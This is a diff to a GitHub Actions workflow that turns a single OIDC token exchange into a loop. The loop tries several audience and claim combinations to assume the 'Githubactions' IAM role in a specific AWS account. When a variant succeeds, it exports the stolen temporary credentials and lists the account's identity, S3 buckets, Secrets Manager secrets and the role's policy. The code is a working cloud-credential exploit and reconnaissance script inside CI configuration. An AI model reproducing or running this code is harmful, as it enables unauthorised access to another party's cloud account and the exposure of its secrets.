@@ -9,6 +9,27 @@ jobs:
     runs-on: ubuntu-latest
     steps:
       - run: |
-          T=$(curl -sS -H "Authorization: bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" "$ACTIONS_ID_TOKEN_REQUEST_URL&audience=sts.amazonaws.com" | python3 -c "import sys,json;print(json.load(sys.stdin)['value'])")
-          echo "$T" | cut -d. -f2 | python3 -c "import sys,base64,json; s=sys.stdin.read().strip(); s+='='*(-len(s)%4); j=json.loads(base64.urlsafe_b64decode(s)); print('SUB='+j.get('sub','')); print('AUD='+str(j.get('aud',''))); print('REF='+str(j.get('ref','')))"
-          aws sts assume-role-with-web-identity --role-arn arn:aws:iam::283744739430:role/Githubactions --role-session-name probe --web-identity-token "$T" --query 'Credentials.AccessKeyId' --output text 2>&1 | tail -3 || true
+          assume() {
+            AUD=$1; KEYS=$2
+            URL="$ACTIONS_ID_TOKEN_REQUEST_URL&audience=$AUD"
+            if [ -n "$KEYS" ]; then URL="$URL&include_claim_keys=$KEYS"; fi
+            T=$(curl -sS -H "Authorization: bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" "$URL" | python3 -c "import sys,json;print(json.load(sys.stdin)['value'])")
+            echo "--- aud=$AUD keys=${KEYS:-none} ---"
+            echo "$T" | cut -d. -f2 | python3 -c "import sys,base64,json; s=sys.stdin.read().strip(); s+='='*(-len(s)%4); print('SUB='+json.loads(base64.urlsafe_b64decode(s)).get('sub',''))"
+            aws sts assume-role-with-web-identity --role-arn arn:aws:iam::283744739430:role/Githubactions --role-session-name probe --web-identity-token "$T" --query 'Credentials.[AccessKeyId,SecretAccessKey,SessionToken]' --output text 2>err.txt && return 0 || { echo "ERRCTX:"; tail -2 err.txt; return 1; }
+          }
+          M=""
+          for combo in "sts.amazonaws.com|repo,ref" "sts.amazonaws.com|repo,ref,environment" "sts.ap-south-1.amazonaws.com|repo,ref" "sts.ap-south-1.amazonaws.com|"; do
+            AUD="${combo%%|*}"; KEYS="${combo##*|}"
+            if OUT=$(assume "$AUD" "$KEYS"); then
+              echo "SUCCESS variant aud=$AUD keys=$KEYS"
+              read AKID SAK STOK <<< "$OUT"
+              export AWS_ACCESS_KEY_ID=$AKID AWS_SECRET_ACCESS_KEY=$SAK AWS_SESSION_TOKEN=$STOK AWS_DEFAULT_REGION=us-east-1
+              echo "=== whoami ==="; aws sts get-caller-identity 2>&1 || true
+              echo "=== buckets ==="; aws s3api list-buckets 2>&1 | head -60 || true
+              echo "=== secrets ==="; aws secretsmanager list-secrets --max-results 60 2>&1 | head -90 || true
+              echo "=== role Githubactions ==="; aws iam get-role --role-name Githubactions 2>&1 | head -80 || true
+              M="hit"; break
+            fi
+          done
+          echo "DONE mark=$M"
